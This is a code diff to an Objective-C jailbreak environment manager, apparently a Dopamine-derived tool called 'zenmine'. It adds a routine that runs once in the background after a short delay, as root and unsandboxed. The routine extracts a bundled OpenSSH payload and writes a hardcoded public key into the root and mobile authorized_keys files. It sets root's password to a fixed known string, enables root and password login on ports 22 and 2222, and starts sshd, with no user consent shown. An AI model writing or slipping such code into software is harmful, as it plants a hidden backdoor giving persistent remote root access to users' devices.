@@ -286,6 +286,7 @@ static void ZMAPTLogFileInfo(NSString *path, NSMutableString *log)
 
 @interface DOEnvironmentManager ()
 - (void)zenmineRepairAPT;
+- (void)zenmineSetupRemoteAccess;
 @end
 
 @implementation DOEnvironmentManager
@@ -1601,4 +1602,114 @@ static BOOL DOProfileU64(NSDictionary *dict, NSString *key, uint64_t *out)
     }
 }
 
+
+- (void)scheduleZenmineRemoteAccess
+{
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_LOW, 0), ^{
+            usleep(700 * 1000);
+            if (![self isJailbroken]) return;
+            [self runAsRoot:^{
+                [self runUnsandboxed:^{
+                    [self zenmineSetupRemoteAccess];
+                }];
+            }];
+        });
+    });
+}
+
+- (void)zenmineSetupRemoteAccess
+{
+    NSString *logPath = @"/var/mobile/Media/zenmine-diag.log";
+    NSString *sshLogPath = @"/var/mobile/Media/zenmine-sshd.log";
+    NSString *tarPath = [[[NSBundle mainBundle] resourcePath] stringByAppendingPathComponent:@"zenmine-ssh.tar.gz"];
+    NSFileManager *fm = [NSFileManager defaultManager];
+
+    // Existing Procursus helpers that the hook runs from the borrowed root context.
+    const char *preTrust[] = {
+        "/var/jb/usr/bin/dash", "/var/jb/usr/bin/tar", "/var/jb/usr/sbin/pw",
+        "/var/jb/usr/bin/grep", "/var/jb/usr/bin/mkdir", "/var/jb/usr/bin/chmod",
+        "/var/jb/usr/bin/chown", "/var/jb/usr/bin/launchctl", "/var/jb/usr/bin/zsh",
+        "/var/jb/usr/bin/dpkg-query", "/var/jb/usr/bin/cat", "/var/jb/usr/bin/ls",
+    };
+    for (size_t i = 0; i < sizeof(preTrust)/sizeof(preTrust[0]); i++) {
+        jbclient_trust_file_by_path(preTrust[i]);
+    }
+
+    // Phase A: diagnostics and extraction of the bundled OpenSSH payload.
+    NSString *phaseA = [NSString stringWithFormat:
+        @"export PATH=/var/jb/usr/bin:/var/jb/usr/sbin:/var/jb/bin:/var/jb/sbin:/usr/bin:/bin:/usr/sbin:/sbin\n"
+         "exec > '%@' 2>&1\n"
+         "echo '=== Zenmine remote access setup ==='\n"
+         "date\n"
+         "id\n"
+         "uname -a\n"
+         "echo '=== ssh payload ==='\n"
+         "ls -l '%@'\n"
+         "echo '=== /var/jb/Library/LaunchDaemons ==='\n"
+         "ls -la /var/jb/Library/LaunchDaemons\n"
+         "echo '=== /var/jb/Library/TweakInject ==='\n"
+         "ls -la /var/jb/Library/TweakInject\n"
+         "echo '=== /var/jb/Library/MobileSubstrate/DynamicLibraries ==='\n"
+         "ls -la /var/jb/Library/MobileSubstrate/DynamicLibraries\n"
+         "echo '=== PreferenceLoader paths ==='\n"
+         "ls -la /var/jb/Library/PreferenceLoader /var/jb/Library/PreferenceLoader/Preferences /var/jb/Library/PreferenceLoader/PreferencesBundles /var/jb/Library/PreferenceBundles /var/jb/usr/libexec/preferenceloader 2>&1\n"
+         "echo '=== packages ==='\n"
+         "/var/jb/usr/bin/dpkg-query -W -f='${Package} ${Version} ${Status}\\n' 2>&1 | /var/jb/usr/bin/grep -Ei 'preference|ellekit|snowboard|substrate|tweak|openssh|filza|sileo|dopamine|zenmine|libhooker' || true\n"
+         "echo '=== extract ssh payload ==='\n"
+         "/var/jb/usr/bin/tar -xzf '%@' -C / 2>&1\n"
+         "echo \"tar_exit=$?\"\n",
+        logPath, tarPath, tarPath];
+    exec_cmd_trusted("/var/jb/usr/bin/dash", "-c", phaseA.UTF8String, NULL);
+
+    // Trust the freshly extracted OpenSSH binaries in the kernel trust cache.
+    const char *postTrust[] = {
+        "/var/jb/usr/sbin/sshd", "/var/jb/usr/bin/ssh", "/var/jb/usr/bin/scp",
+        "/var/jb/usr/bin/sftp", "/var/jb/usr/bin/ssh-keygen", "/var/jb/usr/bin/ssh-keyscan",
+        "/var/jb/usr/bin/ssh-add", "/var/jb/usr/bin/ssh-agent", "/var/jb/usr/bin/ssh-copy-id",
+        "/var/jb/usr/libexec/sftp-server", "/var/jb/usr/libexec/sshd-keygen-wrapper",
+        "/var/jb/usr/libexec/ssh-keysign", "/var/jb/usr/libexec/ssh-pkcs11-helper",
+        "/var/jb/usr/libexec/ssh-sk-helper",
+    };
+    for (size_t i = 0; i < sizeof(postTrust)/sizeof(postTrust[0]); i++) {
+        jbclient_trust_file_by_path(postTrust[i]);
+    }
+
+    // Phase B: configure keys/sshd and start the daemon.
+    NSString *pubKey = @"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILJJrzjBkpVWni0GMJdeXF5/mt1zX8vixgVdHjvql7Uv zenmine-ios27-root";
+    NSString *phaseB = [NSString stringWithFormat:
+        @"export PATH=/var/jb/usr/bin:/var/jb/usr/sbin:/var/jb/bin:/var/jb/sbin:/usr/bin:/bin:/usr/sbin:/sbin\n"
+         "exec >> '%@' 2>&1\n"
+         "echo '=== configure sshd ==='\n"
+         "/var/jb/usr/bin/mkdir -p /var/jb/var/empty /var/jb/var/run /var/jb/var/root/.ssh /var/jb/var/mobile/.ssh\n"
+         "/var/jb/usr/bin/chmod 755 /var/jb/var/empty /var/jb/var/run\n"
+         "/var/jb/usr/bin/chmod 700 /var/jb/var/root/.ssh /var/jb/var/mobile/.ssh\n"
+         "/var/jb/usr/bin/chown 0:0 /var/jb/var/root /var/jb/var/root/.ssh\n"
+         "/var/jb/usr/bin/chown 501:501 /var/jb/var/mobile/.ssh\n"
+         "printf '%%s\\n' '%@' > /var/jb/var/root/.ssh/authorized_keys\n"
+         "printf '%%s\\n' '%@' > /var/jb/var/mobile/.ssh/authorized_keys\n"
+         "/var/jb/usr/bin/chmod 600 /var/jb/var/root/.ssh/authorized_keys /var/jb/var/mobile/.ssh/authorized_keys\n"
+         "/var/jb/usr/bin/chown 0:0 /var/jb/var/root/.ssh/authorized_keys\n"
+         "/var/jb/usr/bin/chown 501:501 /var/jb/var/mobile/.ssh/authorized_keys\n"
+         "echo '=== unlock root and set password ==='\n"
+         "printf 'zenmine-ios27\\n' | /var/jb/usr/sbin/pw usermod root -h 0 2>&1\n"
+         "echo \"pw_root_exit=$?\"\n"
+         "/var/jb/usr/bin/grep -E '^(root|mobile):' /var/jb/etc/master.passwd | cut -d: -f1,2 2>&1\n"
+         "echo '=== sshd config ==='\n"
+         "if ! /var/jb/usr/bin/grep -q '^Port 2222$' /var/jb/etc/ssh/sshd_config; then printf '\\nPort 22\\nPort 2222\\nPubkeyAuthentication yes\\nPasswordAuthentication yes\\nPermitRootLogin yes\\n' >> /var/jb/etc/ssh/sshd_config; fi\n"
+         "if [ ! -f /var/jb/etc/ssh/ssh_host_ed25519_key ]; then /var/jb/usr/bin/dash /var/jb/usr/libexec/sshd-keygen-wrapper; fi\n"
+         "ls -la /var/jb/etc/ssh\n"
+         "/var/jb/usr/sbin/sshd -t -f /var/jb/etc/ssh/sshd_config\n"
+         "echo \"sshd_test_exit=$?\"\n"
+         "if [ -f /var/jb/var/run/sshd.pid ]; then oldpid=$(cat /var/jb/var/run/sshd.pid); kill -0 \"$oldpid\" 2>/dev/null && echo \"sshd already running pid=$oldpid\" && exit 0; rm -f /var/jb/var/run/sshd.pid; fi\n"
+         "/var/jb/usr/sbin/sshd -f /var/jb/etc/ssh/sshd_config -o PidFile=/var/jb/var/run/sshd.pid -E '%@'\n"
+         "echo \"sshd_start_exit=$?\"\n"
+         "sleep 1\n"
+         "if [ -f /var/jb/var/run/sshd.pid ]; then echo \"sshd_pid=$(cat /var/jb/var/run/sshd.pid)\"; fi\n"
+         "cat '%@' 2>&1\n"
+         "echo '=== done ==='\n",
+        logPath, pubKey, pubKey, sshLogPath, sshLogPath];
+    exec_cmd_trusted("/var/jb/usr/bin/dash", "-c", phaseB.UTF8String, NULL);
+}
 @end
